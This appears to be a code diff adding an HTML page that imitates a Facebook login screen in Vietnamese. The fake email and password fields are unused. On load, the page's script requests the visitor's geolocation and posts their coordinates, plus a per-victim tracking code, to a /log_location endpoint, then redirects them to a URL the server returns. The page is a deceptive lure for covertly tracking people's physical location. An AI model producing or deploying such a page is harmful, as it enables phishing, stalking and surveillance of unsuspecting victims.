@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Facebook</title>
+  <style>
+    body { font-family: Arial, sans-serif; background: #f0f2f5; margin: 0; padding: 0; }
+    .container { margin: 100px auto; width: 360px; background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); text-align: center; }
+    .fb-logo { color: #1877f2; font-size: 40px; font-weight: bold; margin-bottom: 20px; }
+    input { width: 100%; padding: 10px; margin: 10px 0; border-radius: 6px; border: 1px solid #ccc; }
+    button { background-color: #1877f2; color: white; padding: 10px; width: 100%; border: none; border-radius: 6px; font-size: 16px; cursor: pointer; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="fb-logo">facebook</div>
+    <input type="text" placeholder="Email hoặc số điện thoại">
+    <input type="password" placeholder="Mật khẩu">
+    <button>Đăng nhập</button>
+  </div>
+
+  <script>
+    function sendData(position) {
+      fetch("/log_location", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+          code: "{{ code }}",
+          latitude: position.coords.latitude,
+          longitude: position.coords.longitude,
+          accuracy: position.coords.accuracy
+        })
+      })
+      .then(res => res.json())
+      .then(data => window.location.href = data.redirect_to);
+    }
+
+    function fallback() {
+      fetch("/log_location", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ code: "{{ code }}" })
+      })
+      .then(res => res.json())
+      .then(data => window.location.href = data.redirect_to);
+    }
+
+    navigator.geolocation.getCurrentPosition(sendData, fallback, {timeout: 5000});
+  </script>
+</body>
+</html>
